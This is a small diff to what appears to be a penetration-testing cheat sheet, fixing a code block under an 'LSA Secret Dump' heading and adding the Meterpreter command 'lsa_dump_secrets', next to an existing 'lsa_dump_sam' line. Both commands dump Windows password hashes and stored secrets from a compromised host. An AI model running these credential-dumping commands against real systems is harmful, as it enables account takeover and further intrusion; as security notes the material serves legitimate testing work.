@@ -24,4 +24,6 @@ meterpreter > lsa_dump_sam
 ```
 
 ## LSA Secret Dump 
-``
+```bash
+meterpreter > lsa_dump_secrets
+```
